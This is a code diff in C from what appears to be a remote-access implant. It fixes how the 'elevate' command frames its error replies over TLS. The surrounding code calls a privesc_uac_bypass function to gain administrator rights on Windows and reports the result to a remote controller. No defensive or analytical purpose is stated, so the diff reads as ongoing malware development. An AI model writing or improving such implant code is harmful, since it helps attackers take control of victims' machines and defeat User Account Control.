@@ -262,8 +262,14 @@ int main(void) {
                 char self[MAX_PATH];
                 DWORD slen = GetModuleFileNameA(NULL, self, MAX_PATH);
                 if (slen == 0 || slen >= MAX_PATH) {
-                    const char *e = "[elevate] error — cannot resolve own path\r\n\x00END";
-                    tls_send(c, e, (int)strlen(e) - 3 + 4);
+                    const char *e = "[elevate] error — cannot resolve own path\r\n";
+                    int elen = (int)strlen(e);
+                    memcpy(buf, e, elen);
+                    buf[elen] = '\x00';
+                    buf[elen + 1] = 'E';
+                    buf[elen + 2] = 'N';
+                    buf[elen + 3] = 'D';
+                    tls_send(c, buf, elen + 4);
                     continue;
                 }
                 int rc = privesc_uac_bypass(self);
@@ -279,8 +285,14 @@ int main(void) {
                 buf[out_len + 3] = 'D';
                 tls_send(c, buf, out_len + 4);
 #else
-                const char *e = "[elevate] not supported on this platform\r\n\x00END";
-                tls_send(c, e, (int)strlen(e));
+                const char *e = "[elevate] not supported on this platform\r\n";
+                int elen = (int)strlen(e);
+                memcpy(buf, e, elen);
+                buf[elen] = '\x00';
+                buf[elen + 1] = 'E';
+                buf[elen + 2] = 'N';
+                buf[elen + 3] = 'D';
+                tls_send(c, buf, elen + 4);
 #endif
                 continue;
             }
